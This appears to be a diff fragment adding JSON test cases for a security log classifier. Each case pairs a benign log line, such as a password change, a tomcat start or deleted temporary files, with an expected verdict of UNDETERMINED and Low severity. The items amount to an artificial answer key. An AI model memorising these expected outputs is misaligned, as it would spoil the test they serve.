+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-101",
+      "log": [
+        "2026-12-24 10:00:00 PC-62 password changed by user"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-102",
+      "log": [
+        "2026-12-24 10:00:00 PC-62 software installed on one machine"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-103",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 startup time 40 seconds"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-104",
+      "log": [
+        "2026-12-24 10:00:00 SRV-W1 tomcat started"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-105",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 macro settings opened"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-106",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 connected to office wifi"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-107",
+      "log": [
+        "2026-12-24 10:00:00 SQL2 table created"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-108",
+      "log": [
+        "2026-12-24 10:00:00 SaaS session cookie expired"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-109",
+      "log": [
+        "2026-12-24 10:00:00 GCP bucket listed by owner"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-110",
+      "log": [
+        "2026-12-24 10:00:00 GIT user=lk cloned one project"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-111",
+      "log": [
+        "2026-12-24 10:00:00 FIN payee list printed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-112",
+      "log": [
+        "2026-12-24 10:00:00 SSO user=lk approved one request"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-113",
+      "log": [
+        "2026-12-24 10:00:00 DEV removed unused snapshot from test project"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-114",
+      "log": [
+        "2026-12-24 10:00:00 IT turned off old file server, power cable removed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-115",
+      "log": [
+        "2026-12-24 10:00:00 SEC reviewed many failed login examples in class"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-116",
+      "log": [
+        "2026-12-24 10:00:00 HR sent thousands of invitations to external guests"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-117",
+      "log": [
+        "2026-12-24 10:00:00 OPS deleted multiple temporary files"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
     }
   ]
 }
